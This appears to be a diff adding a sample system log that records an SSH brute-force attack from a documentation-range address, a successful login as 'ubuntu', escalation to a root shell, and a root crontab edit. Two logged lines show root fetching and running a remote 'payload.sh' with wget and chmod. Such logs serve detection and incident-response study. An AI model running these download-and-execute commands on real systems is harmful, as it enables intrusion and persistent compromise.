@@ -1,0 +1,19 @@
+Jun 14 02:10:01 webserver sshd[3100]: Failed password for invalid user admin from 203.0.113.45 port 41122 ssh2
+Jun 14 02:10:02 webserver sshd[3101]: Failed password for invalid user admin from 203.0.113.45 port 41123 ssh2
+Jun 14 02:10:03 webserver sshd[3102]: Failed password for root from 203.0.113.45 port 41124 ssh2
+Jun 14 02:10:04 webserver sshd[3103]: Failed password for root from 203.0.113.45 port 41125 ssh2
+Jun 14 02:10:05 webserver sshd[3104]: Failed password for ubuntu from 203.0.113.45 port 41126 ssh2
+Jun 14 02:10:06 webserver sshd[3105]: Failed password for ubuntu from 203.0.113.45 port 41127 ssh2
+Jun 14 02:10:07 webserver sshd[3106]: Failed password for deploy from 203.0.113.45 port 41128 ssh2
+Jun 14 02:10:08 webserver sshd[3107]: Failed password for deploy from 203.0.113.45 port 41129 ssh2
+Jun 14 02:10:09 webserver sshd[3108]: Failed password for git from 203.0.113.45 port 41130 ssh2
+Jun 14 02:10:10 webserver sshd[3109]: Failed password for git from 203.0.113.45 port 41131 ssh2
+Jun 14 02:10:11 webserver sshd[3110]: Failed password for oracle from 203.0.113.45 port 41132 ssh2
+Jun 14 02:10:12 webserver sshd[3111]: Failed password for postgres from 203.0.113.45 port 41133 ssh2
+Jun 14 02:10:13 webserver sshd[3112]: Accepted password for ubuntu from 203.0.113.45 port 41134 ssh2
+Jun 14 02:10:14 webserver sshd[3112]: pam_unix(sshd:session): session opened for user ubuntu by (uid=0)
+Jun 14 02:10:20 webserver sudo[3120]: ubuntu : TTY=pts/0 ; PWD=/home/ubuntu ; USER=root ; COMMAND=/bin/bash
+Jun 14 02:10:21 webserver sudo[3121]: pam_unix(sudo:session): session opened for user root by ubuntu(uid=1000)
+Jun 14 02:10:35 webserver bash[3130]: root: wget http://203.0.113.45/payload.sh -O /tmp/payload.sh
+Jun 14 02:10:36 webserver bash[3131]: root: chmod +x /tmp/payload.sh && /tmp/payload.sh
+Jun 14 02:10:40 webserver crontab[3140]: root edited crontabs for root (user root, pid 3140)
